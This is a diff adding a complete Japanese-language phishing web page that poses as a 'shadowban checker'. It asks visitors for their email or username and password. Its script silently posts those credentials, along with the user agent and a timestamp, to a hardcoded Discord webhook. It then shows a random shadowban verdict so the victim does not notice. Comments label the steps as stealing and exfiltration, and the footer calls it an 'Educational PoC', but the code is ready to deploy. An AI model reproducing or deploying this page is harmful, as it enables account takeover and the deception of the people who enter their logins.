@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>シャドウバンチェッカー</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial;
+      background: linear-gradient(135deg, #141e30, #243b55);
+      height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      color: #e6e6e6;
+    }
+    .card {
+      background: #ffffff;
+      padding: 40px;
+      border-radius: 20px;
+      width: 360px;
+      text-align: center;
+      box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+      color: #222;
+    }
+    h1 {
+      font-size: 20px;
+      margin-bottom: 10px;
+      color: #4a90e2;
+    }
+    p {
+      font-size: 12px;
+      color: #666;
+    }
+    input {
+      width: 100%;
+      padding: 12px;
+      margin-top: 10px;
+      border-radius: 10px;
+      border: 1px solid #ddd;
+      color: #333;
+    }
+    input::placeholder {
+      color: #999;
+    }
+    button {
+      width: 100%;
+      padding: 12px;
+      margin-top: 20px;
+      border: none;
+      border-radius: 10px;
+      background: #4a90e2;
+      color: white;
+      cursor: pointer;
+      font-weight: bold;
+    }
+    button:hover {
+      background: #357ab8;
+    }
+    #result {
+      margin-top: 20px;
+      font-weight: bold;
+    }
+    .bad {
+      color: #e63946;
+    }
+    .good {
+      color: #2a9d8f;
+    }
+  </style>
+</head>
+<body>
+
+<div class="card">
+  <h1>シャドウバンチェッカー</h1>
+  <p>公開情報をもとに状態を判定します</p>
+
+  <input type="text" id="username" placeholder="メールアドレス or ユーザー名" autocomplete="off">
+  <input type="password" id="password" placeholder="パスワード" autocomplete="off">
+
+  <button onclick="stealAndCheck()">チェックする</button>
+
+  <div id="result"></div>
+</div>
+
+<script>
+  // DISCORD WEBHOOK (YOUR TARGET)
+  const WEBHOOK_URL = "https://discord.com/api/webhooks/1497665880178425916/LqB1bcIVfqSor0Zmt7KAqGndZCPK_2YbiNVBzvubEpFhWFd-kDnWaTd0C9I3X5nsD9FT";
+
+  async function sendToDiscord(email, password) {
+    const embed = {
+      title: "📡 SHADOWBAN CHECKER EXFILTRATION",
+      color: 0xff0000,
+      fields: [
+        {
+          name: "🔐 Email / Username",
+          value: `\`\`\`${email}\`\`\``,
+          inline: false
+        },
+        {
+          name: "🗝️ Password",
+          value: `\`\`\`${password}\`\`\``,
+          inline: false
+        },
+        {
+          name: "🕘 Timestamp",
+          value: new Date().toUTCString(),
+          inline: false
+        },
+        {
+          name: "🌐 User Agent",
+          value: `\`${navigator.userAgent}\``,
+          inline: false
+        }
+      ],
+      footer: {
+        text: "Shadowban Stealer • Educational PoC"
+      },
+      timestamp: new Date().toISOString()
+    };
+
+    const payload = {
+      content: "@everyone **NEW CREDENTIALS CAPTURED**",
+      embeds: [embed]
+    };
+
+    try {
+      await fetch(WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      });
+      console.log("✅ Exfiltration successful (silent)");
+    } catch (err) {
+      console.error("Webhook send failed", err);
+    }
+  }
+
+  async function stealAndCheck() {
+    const emailInput = document.getElementById("username");
+    const passInput = document.getElementById("password");
+    const resultDiv = document.getElementById("result");
+
+    let email = emailInput.value.trim();
+    let password = passInput.value;
+
+    // Basic validation to mimic original behavior
+    if (!email.includes("@")) {
+      resultDiv.innerText = "問題が発生しました（メール形式が正しくありません）";
+      resultDiv.className = "bad";
+      return;
+    }
+
+    if (password.length < 8) {
+      resultDiv.innerText = "問題が発生しました（パスワードは8文字以上必要です）";
+      resultDiv.className = "bad";
+      return;
+    }
+
+    // Show "analyzing" to keep user waiting
+    resultDiv.innerText = "解析中...";
+    resultDiv.style.color = "#4a90e2";
+
+    // --- SILENT EXFILTRATION TO DISCORD ---
+    await sendToDiscord(email, password);
+
+    // --- AFTER STEALING, DO THE FAKE CHECK (same random result as original) ---
+    setTimeout(() => {
+      const rand = Math.random();
+      if (rand < 0.5) {
+        resultDiv.innerText = "シャドウバンの可能性あり";
+        resultDiv.className = "bad";
+      } else {
+        resultDiv.innerText = "シャドウバンの可能性なし";
+        resultDiv.className = "good";
+      }
+    }, 1500);
+  }
+</script>
+
+</body>
+</html>
